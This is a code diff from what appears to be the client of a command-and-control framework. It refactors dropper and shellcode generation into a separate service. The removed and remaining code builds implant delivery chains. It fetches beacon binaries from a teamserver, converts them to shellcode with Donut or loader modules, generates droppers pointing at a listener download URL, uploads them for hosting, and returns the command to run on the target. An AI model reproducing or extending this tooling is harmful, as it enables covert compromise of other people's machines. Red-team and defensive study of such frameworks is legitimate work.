@@ -36,10 +36,13 @@ from .panel_style import apply_dark_panel_style
 from .TerminalModules.Batcave import batcave
 
 from .module_discovery import GeneratorKind, ModuleDiscoveryService, default_discovery_request
+from .local_generation_service import (
+    GenerateDropperRequest, LocalGenerationService,
+    create_donut_shellcode, donut_arch_value, make_beacon_file_path, normalize_windows_arch,
+)
 
 logger = logging.getLogger(__name__)
 _activeWorkerThreads = set()
-_dropperGenerationLock = Lock()
 
 
 def _keepWorkerThreadAlive(thread, worker):
@@ -402,81 +405,19 @@ def _readSanitizedTerminalHistory(path: str) -> list[str]:
 
 
 def normalizeWindowsArch(arch):
-    normalized = (arch or "").lower()
-    if normalized in ("amd64", "x86_64"):
-        return "x64"
-    if normalized in ("i386", "i686"):
-        return "x86"
-    if normalized == "aarch64":
-        return "arm64"
-    if normalized in SupportedWindowsArchs:
-        return normalized
-    return ""
+    return normalize_windows_arch(arch)
 
 
 def donutArchValue(arch):
-    # Python donut follows Donut's C constants for x86/x64. Some packaged
-    # versions may reject ARM64 even though the teamserver-side Donut supports it.
-    if arch == "x86":
-        return 1
-    if arch == "x64":
-        return 2
-    if arch == "arm64":
-        return 4
-    return 2
+    return donut_arch_value(arch)
 
 
 def makeBeaconFilePath(targetOs, targetArch):
-    if (targetOs or "").lower() == "windows":
-        return "./" + BeaconFileWindowsPattern.format(targetArch)
-    return "./" + BeaconFileLinuxGenerated
+    return make_beacon_file_path(targetOs, targetArch)
 
 
 def createDonutShellcode(beaconFilePath, beaconArg, targetArch, outputPath=DonutShellcodeFileName):
-    outputPath = os.path.abspath(outputPath)
-    if os.path.exists(outputPath):
-        os.remove(outputPath)
-
-    code = r"""
-import os
-import sys
-import donut
-
-result = donut.create(file=sys.argv[1], params=sys.argv[2], arch=int(sys.argv[3]))
-output_path = sys.argv[4]
-if isinstance(result, bytes) and result:
-    with open(output_path, "wb") as output:
-        output.write(result)
-elif isinstance(result, bytearray) and result:
-    with open(output_path, "wb") as output:
-        output.write(bytes(result))
-elif not os.path.isfile(output_path):
-    raise RuntimeError("donut.create did not return shellcode and did not create the output file")
-"""
-
-    completed = subprocess.run(
-        [
-            sys.executable,
-            "-c",
-            code,
-            beaconFilePath,
-            beaconArg,
-            str(donutArchValue(targetArch)),
-            outputPath,
-        ],
-        cwd=os.getcwd(),
-        capture_output=True,
-        text=True,
-    )
-
-    if completed.returncode < 0:
-        return f"Donut shellcode generation crashed with signal {-completed.returncode}."
-    if completed.returncode != 0:
-        detail = completed.stderr.strip() or completed.stdout.strip() or f"exit code {completed.returncode}"
-        return "Donut shellcode generation failed: " + detail
-    if not os.path.isfile(outputPath) or os.path.getsize(outputPath) == 0:
-        return "Donut shellcode generation failed: output shellcode is missing or empty."
-    return ""
+    return create_donut_shellcode(beaconFilePath, beaconArg, targetArch, outputPath)
 
 
 def extractDropperTargetArch(arguments, defaultArch=DefaultWindowsArch):
@@ -1380,14 +1321,13 @@ class DropperWorker(QObject):
         self.result_ok = False
 
     def run(self):
-        with _dropperGenerationLock:
-            try:
-                self._run()
-            except Exception as exc:
-                logger.exception("Dropper generation failed")
-                self._finish(f"Error: {exc}", ok=False)
-            finally:
-                self._finish("Error: dropper ended without a result.", ok=False)
+        try:
+            self._run()
+        except Exception as exc:
+            logger.exception("Dropper generation failed")
+            self._finish(f"Error: {exc}", ok=False)
+        finally:
+            self._finish("Error: dropper ended without a result.", ok=False)
 
     def _finish(self, result, *, ok=True):
         if not self._resultSent:
@@ -1396,139 +1336,19 @@ class DropperWorker(QObject):
             self.finished.emit(self.commandLine, result)
 
     def _run(self):
-
-        operations = TeamServerOperations(self.grpcClient)
-        listener_info = operations.get_listener_info(self.listenerDownload)
-        logger.debug("DropperWorker GenerateAndHostGeneric start")
-        if not is_response_ok(listener_info):
-            self._finish(listener_info.message, ok=False)
-            return
-        schemeDownload = listener_info.type.lower()
-        ipDownload = listener_info.address
-        portDownload = listener_info.port
-        downloadPath = listener_info.download_uri
-        if not downloadPath:
-            self._finish(ErrorListener, ok=False)
-            return
-
-        if downloadPath[0]=="/":
-            downloadPath = downloadPath[1:]
-
-        if  self.listenerBeacon != self.listenerDownload:
-            listener_info = operations.get_listener_info(self.listenerBeacon)
-            if not is_response_ok(listener_info):
-                self._finish(listener_info.message, ok=False)
-                return
-            scheme = listener_info.type
-            ip = listener_info.address
-            port = listener_info.port
-        else:
-            scheme=schemeDownload
-            ip=ipDownload
-            port=portDownload
-
-        targetOs = "windows"
-        for module in DropperModules:
-            if self.moduleName == module.__name__.lower():
-                logger.debug("DropperWorker GenerateAndHostGeneric check OS for module: %s", self.moduleName)
-                try:
-                    getTargetOs = getattr(module, "getTargetOsExploration")
-                    logger.debug("Dropper module %s target OS hook: %s", self.moduleName, getTargetOs)
-                    targetOs = getTargetOs().lower()
-                    logger.debug("Dropper module %s target OS: %s", self.moduleName, targetOs)
-                except AttributeError:
-                    targetOs = "windows"
-
-        binary = operations.get_beacon_binary(
-            self.listenerBeacon, targetOs, self.targetArch if targetOs == "windows" else "")
-        if not is_response_ok(binary):
-            self._finish(binary.message, ok=False)
-            return
-
-        beaconFilePath = makeBeaconFilePath(targetOs, self.targetArch)
-        with open(beaconFilePath, "wb") as beaconFile:
-            beaconFile.write(binary.data)
-
-        beaconArg = ip+" "+port
-        if scheme==HttpType or scheme==HttpsType:
-            beaconArg = beaconArg+" "+scheme
-
-        urlDownload =  schemeDownload + "://" + ipDownload + ":" + portDownload + "/" + downloadPath
-
-        logger.debug("DropperWorker GenerateAndHostGeneric urlDownload: %s", urlDownload)
-
-        # Generate the payload
-        droppersPath = []
-        shellcodesPath = []
-        cmdToRun = ""
-        for module in DropperModules:
-            if self.moduleName == module.__name__.lower():
-                logger.debug("GenerateAndHostGeneric DropperModule: %s", self.moduleName)
-
-                shellcodeGenerator = self.shellcodeGenerator
-                shellcodeGeneratorLower = shellcodeGenerator.lower()
-                rawshellcode = ""
-
-                # Check shellcode generator
-                if shellcodeGeneratorLower == ShellcodeGeneratorDonut.lower():
-                    logger.debug(DonutShellcodeGeneratorMessage)
-                    donutError = createDonutShellcode(beaconFilePath, beaconArg, self.targetArch)
-                    if donutError:
-                        self._finish("Error: " + donutError, ok=False)
-                        return
-                    beaconArg = ""
-                    beaconFilePath = ""
-                    rawshellcode = DonutShellcodeFileName
-
-                else:
-                    for ShellCodeModule in ShellCodeModules:
-                        logger.debug("ShellCodeModule: %s", ShellCodeModule)
-
-                        if shellcodeGeneratorLower == ShellCodeModule.__name__.lower():
-                            logger.debug("GenerateAndHostGeneric ShellCodeModule: %s", ShellCodeModule.__name__)
-
-                            genShellcode = getattr(ShellCodeModule, "buildLoaderShellcode")
-                            genShellcode(beaconFilePath, "", beaconArg, 3)
-
-                            beaconArg = ""
-                            beaconFilePath = ""
-                            rawshellcode = ModuleShellcodeFileName
-
-                genPayload = getattr(module, DropperModuleGeneratePayloadFunction)
-                droppersPath, shellcodesPath, cmdToRun = genPayload(beaconFilePath, beaconArg, rawshellcode, urlDownload, self.additionalArgs)
-
-        # Upload the file and get the path
-        for dropperPath in droppersPath:
-            try:
-                with open(dropperPath, mode='rb') as fileDesc:
-                    payload = fileDesc.read()
-            except IOError:
-                self._finish(ErrorFileNotFound, ok=False)
-                return  
-
-            filename = os.path.basename(dropperPath)
-            upload = operations.upload_listener_file(self.listenerDownload, filename, payload)
-            if not is_response_ok(upload):
-                self._finish(upload.message, ok=False)
-                return
-
-        for shellcodePath in shellcodesPath:
-            try:
-                with open(shellcodePath, mode='rb') as fileDesc:
-                    payload = fileDesc.read()
-            except IOError:
-                self._finish(ErrorFileNotFound, ok=False)
-                return  
-
-            filename = os.path.basename(shellcodePath)
-            upload = operations.upload_listener_file(self.listenerDownload, filename, payload)
-            if not is_response_ok(upload):
-                self._finish(upload.message, ok=False)
-                return
-
-        result = cmdToRun 
-        self._finish(result)
-        return
+        service = LocalGenerationService(
+            TeamServerOperations(self.grpcClient), DropperModules, ShellCodeModules,
+            donut_builder=createDonutShellcode,
+        )
+        result = service.generate(GenerateDropperRequest(
+            module=self.moduleName,
+            download_listener_hash=self.listenerDownload,
+            beacon_listener_hash=self.listenerBeacon,
+            shellcode_generator=self.shellcodeGenerator,
+            target_arch=self.targetArch,
+            additional_args=tuple(self.additionalArgs),
+        ))
+        self._finish(result.execution_command if result.ok else f"Error: {result.error.message}", ok=result.ok)
 
 
 class CommandEditor(CompletionInput):
